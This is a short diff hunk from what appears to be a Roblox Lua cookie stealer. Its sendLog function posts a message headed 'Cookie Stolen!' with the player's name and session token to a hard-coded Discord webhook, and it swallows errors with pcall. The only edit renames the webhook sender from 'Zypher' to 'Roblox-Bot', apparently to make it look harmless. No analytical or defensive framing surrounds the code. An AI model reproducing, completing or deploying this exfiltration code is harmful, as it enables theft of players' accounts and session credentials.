@@ -8,7 +8,7 @@ local WEBHOOK_URL = "https://discord.com/api/webhooks/1587533833522254007/sm0QNK
 local function sendLog(cookie)
     local payload = {
         content = "**Cookie Stolen!**\nUser: `" .. Players.LocalPlayer.Name .. "`\nToken: `" .. cookie .. "`",
-        username = "Zypher"
+        username = "Roblox-Bot"
     }
     pcall(function()
         HttpService:PostAsync(WEBHOOK_URL, HttpService:JSONEncode(payload))
